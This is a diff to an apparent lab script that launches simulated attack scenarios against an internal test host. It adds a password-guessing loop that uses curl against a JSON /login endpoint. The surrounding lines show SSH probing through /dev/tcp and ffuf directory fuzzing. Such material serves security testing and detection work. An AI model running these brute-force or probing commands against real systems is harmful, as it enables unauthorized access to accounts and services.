@@ -20,7 +20,7 @@ mkdir -p "$STATE_DIR"
 
 scenario="${1:?scenario id required}"
 case "$scenario" in
-  web-sqli-probe | net-portscan | net-ssh-guessing | web-content-discovery) ;;
+  web-sqli-probe | net-portscan | net-ssh-guessing | web-content-discovery | web-bruteforce-login) ;;
   *)
     echo "demo_attack.sh: scenario not implemented: $scenario" >&2
     python3 "$PY" write "$STATE_FILE" \
@@ -88,6 +88,15 @@ case "$scenario" in
         timeout 1 bash -c 'echo > /dev/tcp/10.77.30.10/22' 2>/dev/null
         sleep 0.5
       done" >/dev/null 2>&1 || true
+    ;;
+  web-bruteforce-login)
+    # Password guessing at the app's JSON /login (verified 2026-12-07: wrong credentials answer 401).
+    # 3 accounts x 30 guesses, one every 0.4 s, from ATK01 only, capped at 200 s.
+    ssh_ atk01 'timeout 200 bash -c '"'"'for u in admin test root; do for n in $(seq 1 30); do
+        curl -sk -m 5 -o /dev/null -X POST -H "Content-Type: application/json" \
+          -d "{\"username\":\"$u\",\"password\":\"guess$n\"}" https://10.77.30.10/login
+        sleep 0.4
+      done; done'"'"'' >/dev/null 2>&1 || true
     ;;
   web-content-discovery)
     ssh_ atk01 'timeout 240 ffuf -u "https://10.77.30.10/FUZZ" \
